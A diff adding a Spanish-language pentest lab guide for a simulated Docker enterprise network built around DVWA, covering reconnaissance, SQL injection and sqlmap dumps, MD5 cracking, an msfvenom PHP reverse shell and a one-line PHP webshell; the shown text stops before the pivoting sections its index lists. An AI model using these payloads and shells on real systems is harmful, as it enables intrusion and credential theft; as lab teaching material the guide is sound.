@@ -1,0 +1,399 @@
+# Guía de Auditoría Pentest
+## Infraestructura Empresarial Simulada — CFT Valparaíso 2026
+
+---
+
+## Índice
+
+1. [Preparación del entorno](#1-preparación-del-entorno)
+2. [Topología y objetivos](#2-topología-y-objetivos)
+3. [Fase 1 — Reconocimiento DMZ](#3-fase-1--reconocimiento-dmz)
+4. [Fase 2 — Explotación Web (DVWA)](#4-fase-2--explotación-web-dvwa)
+   - 4.1 [Fuzzing de directorios con Gobuster](#41-fuzzing-de-directorios-con-gobuster)
+   - 4.2 [SQL Injection](#42-sql-injection)
+   - 4.3 [Automatización con SQLMap](#43-automatización-con-sqlmap)
+   - 4.4 [File Upload — Webshell PHP](#44-file-upload--webshell-php)
+5. [Fase 3 — Post-explotación y Pivoting](#5-fase-3--post-explotación-y-pivoting)
+   - 5.1 [Shell inversa con Metasploit](#51-shell-inversa-con-metasploit)
+   - 5.2 [Túnel SOCKS5 para pivotar](#52-túnel-socks5-para-pivotar)
+6. [Fase 4 — Reconocimiento Red Interna](#6-fase-4--reconocimiento-red-interna)
+7. [Fase 5 — Explotación de Servicios Internos](#7-fase-5--explotación-de-servicios-internos)
+   - 7.1 [FTP — empresa-ftp-legado (10.50.20.30)](#71-ftp--empresa-ftp-legado-105020030)
+   - 7.2 [SSH — empresa-ssh-admin (10.50.20.40)](#72-ssh--empresa-ssh-admin-105020040)
+   - 7.3 [SMB — empresa-smb-archivos (10.50.20.50)](#73-smb--empresa-smb-archivos-105020050)
+   - 7.4 [MySQL — empresa-db-interna (10.50.20.20)](#74-mysql--empresa-db-interna-105020020)
+8. [Resumen de hallazgos](#8-resumen-de-hallazgos)
+
+---
+
+## 1. Preparación del entorno
+
+### 1.1 Levantar el stack
+
+Desde el directorio del proyecto, en la máquina host (Windows):
+
+```bash
+docker compose up -d --build
+```
+
+Verificar que todos los contenedores estén corriendo:
+
+```bash
+docker compose ps
+```
+
+Salida esperada:
+
+```
+NAME                    STATUS
+empresa-web-publica     running
+empresa-db-interna      running
+empresa-ftp-legado      running
+empresa-ssh-admin       running
+empresa-smb-archivos    running
+kali-auditor            running
+```
+
+### 1.2 Ingresar al contenedor Kali
+
+```bash
+docker exec -it kali-auditor /bin/bash
+```
+
+A partir de este punto **todos los comandos se ejecutan dentro de Kali** salvo que se indique lo contrario.
+
+### 1.3 Verificar conectividad inicial
+
+```bash
+# Confirmar nuestra IP en la DMZ
+ip addr show
+
+# Verificar que llegamos al servidor web (único objetivo visible desde DMZ)
+ping -c 3 10.50.10.10
+
+# Confirmar que NO llegamos directamente a la red interna
+ping -c 2 10.50.20.20
+```
+
+> La red corporativa (10.50.20.0/24) **no es alcanzable** desde Kali directamente.  
+> El objetivo de las fases 2 y 3 es cambiar eso.
+
+---
+
+## 2. Topología y objetivos
+
+```
+[KALI AUDITOR]
+10.50.10.99
+     |
+  red-dmz (10.50.10.0/24)
+     |
+[DVWA - servidor-web]         ← PUNTO DE PIVOTE
+10.50.10.10 / 10.50.20.10
+                |
+           red-corporativa (10.50.20.0/24)
+                |
+    ┌───────────┼───────────┐──────────────┐
+    |           |           |              |
+[MySQL]      [FTP]       [SSH]          [SMB]
+10.50.20.20  10.50.20.30  10.50.20.40   10.50.20.50
+```
+
+| Host | IP | Puerto(s) | Servicio |
+|------|-----|-----------|---------|
+| empresa-web-publica | 10.50.10.10 | 80 | DVWA (Apache + PHP) |
+| empresa-db-interna | 10.50.20.20 | 3306 | MySQL 5.7 |
+| empresa-ftp-legado | 10.50.20.30 | 21 | vsftpd |
+| empresa-ssh-admin | 10.50.20.40 | 22 | OpenSSH |
+| empresa-smb-archivos | 10.50.20.50 | 445 | Samba |
+
+---
+
+## 3. Fase 1 — Reconocimiento DMZ
+
+### 3.1 Descubrimiento de hosts
+
+```bash
+nmap -sn 10.50.10.0/24
+```
+
+### 3.2 Escaneo de puertos y versiones
+
+```bash
+nmap -sV -sC -T4 10.50.10.10
+```
+
+Flags usados:
+- `-sV` — detectar versión del servicio
+- `-sC` — scripts NSE por defecto (banner, http-title, etc.)
+- `-T4` — velocidad agresiva
+
+### 3.3 Escaneo completo de puertos
+
+```bash
+nmap -p- -T4 10.50.10.10
+```
+
+### 3.4 Fingerprinting del servidor web
+
+```bash
+curl -I http://10.50.10.10
+```
+
+> **Hallazgo esperado:** Apache corriendo DVWA. La cabecera `Server:` revela la versión de Apache, lo cual es información útil para buscar CVEs.
+
+---
+
+## 4. Fase 2 — Explotación Web (DVWA)
+
+### Acceso inicial a DVWA
+
+Desde el navegador del **host Windows** (no desde Kali):
+
+```
+http://localhost:8080
+```
+
+Credenciales por defecto: `admin / password`
+
+Una vez dentro, ir a **DVWA Security** y establecer el nivel en **Low**.
+
+> En ejercicios avanzados se puede subir a Medium o High para practicar técnicas de bypass.
+
+---
+
+### 4.1 Fuzzing de directorios con Gobuster
+
+```bash
+gobuster dir \
+  -u http://10.50.10.10 \
+  -w /usr/share/wordlists/dirb/common.txt \
+  -t 30 \
+  -x php,html,txt
+```
+
+Con un wordlist más amplio:
+
+```bash
+gobuster dir \
+  -u http://10.50.10.10 \
+  -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt \
+  -t 50 \
+  -x php \
+  -o gobuster_resultado.txt
+```
+
+> **Qué buscar:** archivos de configuración expuestos (`config.php`), paneles de administración, directorios con listado habilitado, y archivos `.txt` accesibles sin autenticación (la extensión `-x txt` los descubrirá).
+
+---
+
+### 4.2 SQL Injection
+
+Navegar a: `DVWA → SQL Injection`
+
+#### Prueba básica de inyección
+
+En el campo **User ID** ingresar:
+
+```sql
+'
+```
+
+Si aparece un error de MySQL, el campo es vulnerable.
+
+#### Extracción de datos — bypass de autenticación
+
+```sql
+' OR '1'='1
+```
+
+#### Identificar número de columnas
+
+```sql
+1' ORDER BY 1-- -
+1' ORDER BY 2-- -
+1' ORDER BY 3-- -
+```
+
+Cuando da error, ya sabes cuántas columnas hay (el número anterior al error).
+
+#### Extraer base de datos actual
+
+```sql
+1' UNION SELECT null, database()-- -
+```
+
+#### Listar tablas
+
+```sql
+1' UNION SELECT null, table_name FROM information_schema.tables WHERE table_schema=database()-- -
+```
+
+#### Volcar usuarios y contraseñas
+
+```sql
+1' UNION SELECT user, password FROM users-- -
+```
+
+> Las contraseñas en DVWA están hasheadas en MD5. Se pueden crackear con John o en tablas rainbow online.
+
+#### Crackear hash MD5 con John
+
+```bash
+echo "5f4dcc3b5aa765d61d8327deb882cf99" > hash.txt
+john hash.txt --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt
+```
+
+---
+
+### 4.3 Automatización con SQLMap
+
+Primero hay que obtener la cookie de sesión DVWA. Desde el navegador del host, abrir las herramientas de desarrollador (F12) → Application → Cookies y copiar el valor de `PHPSESSID`.
+
+```bash
+sqlmap \
+  -u "http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=TU_COOKIE_AQUI; security=low" \
+  --dbs \
+  --batch
+```
+
+Enumerar tablas de la base de datos `dvwa`:
+
+```bash
+sqlmap \
+  -u "http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=TU_COOKIE_AQUI; security=low" \
+  -D dvwa \
+  --tables \
+  --batch
+```
+
+Volcar la tabla de usuarios:
+
+```bash
+sqlmap \
+  -u "http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=TU_COOKIE_AQUI; security=low" \
+  -D dvwa -T users \
+  --dump \
+  --batch
+```
+
+---
+
+### 4.4 File Upload — Webshell PHP
+
+Navegar a: `DVWA → File Upload` (con security en **Low**)
+
+#### Paso 1 — Generar payload PHP con msfvenom (desde Kali)
+
+```bash
+msfvenom \
+  -p php/meterpreter/reverse_tcp \
+  LHOST=10.50.10.99 \
+  LPORT=4444 \
+  -f raw \
+  -o shell.php
+```
+
+> El archivo se crea en `/root/auditoria/shell.php` dentro del contenedor Kali.
+
+#### Paso 2 — Subir el archivo
+
+`shell.php` existe dentro del contenedor Kali, no en el host Windows, por lo que no se puede subir directamente desde el navegador. Hay dos alternativas:
+
+---
+
+**Opción A — Subir con `curl` desde Kali (recomendada)**
+
+Esta es la forma correcta de hacerlo en un pentest real: automatizar la subida sin salir del contenedor.
+
+Primero copiar el `PHPSESSID` desde el navegador del host (igual que en SQLMap):  
+`F12 → Application → Cookies → copiar valor de PHPSESSID`
+
+Luego, desde Kali:
+
+```bash
+curl \
+  -b "PHPSESSID=TU_COOKIE_AQUI; security=low" \
+  -F "uploaded=@/root/auditoria/shell.php;type=image/jpeg" \
+  -F "Upload=Upload" \
+  http://10.50.10.10/vulnerabilities/upload/
+```
+
+> El campo `;type=image/jpeg` cambia el Content-Type declarado — no necesario en nivel Low, pero útil en nivel Medium donde DVWA verifica el MIME type.
+
+Respuesta esperada:
+
+```
+../../hackable/uploads/shell.php succesfully uploaded!
+```
+
+---
+
+**Opción B — Carpeta compartida `workspace/` (la más cómoda)**
+
+El contenedor Kali tiene montada la carpeta `workspace/` como volumen bidireccional.  
+Cualquier archivo guardado ahí aparece instantáneamente en el host Windows.
+
+Desde Kali, generar el payload directamente en la carpeta compartida:
+
+```bash
+msfvenom \
+  -p php/meterpreter/reverse_tcp \
+  LHOST=10.50.10.99 \
+  LPORT=4444 \
+  -f raw \
+  -o /root/auditoria/workspace/shell.php
+```
+
+El archivo `shell.php` aparece de inmediato en `01-junio\workspace\` en Windows.  
+Subir desde el navegador: `http://localhost:8080/vulnerabilities/upload/`
+
+---
+
+**Opción C — `docker cp` puntual**
+
+Para copiar un archivo específico sin usar la carpeta compartida:
+
+```powershell
+# Desde una terminal del host Windows (no dentro de Kali):
+docker cp kali-auditor:/root/auditoria/shell.php .
+```
+
+Luego subir `shell.php` desde el navegador en `localhost:8080`.
+
+---
+
+La URL del webshell activo será:
+
+```
+http://10.50.10.10/hackable/uploads/shell.php
+```
+
+#### Paso 3 — Alternativamente: webshell simple para prueba manual
+
+Si solo se quiere verificar RCE sin Metasploit, crear un archivo `cmd.php`:
+
+```php
+<?php system($_GET['cmd']); ?>
+```
+
+Subirlo y probar:
+
+```
+http://10.50.10.10/hackable/uploads/cmd.php?cmd=id
+http://10.50.10.10/hackable/uploads/cmd.php?cmd=whoami
+http://10.50.10.10/hackable/uploads/cmd.php?cmd=ifconfig
+```
+
+> El resultado de `ifconfig` confirmará que el servidor web tiene dos interfaces de red: una en `10.50.10.x` (DMZ) y otra en `10.50.20.x` (red corporativa) — confirmando que es nuestro punto de pivote.
+
+Para obtener el flag de RCE (fuera del webroot, solo accesible vía shell):
+
+```
+http://10.50.10.10/hackable/uploads/cmd.php?cmd=cat+/flag_rce.txt
+```
+
+---
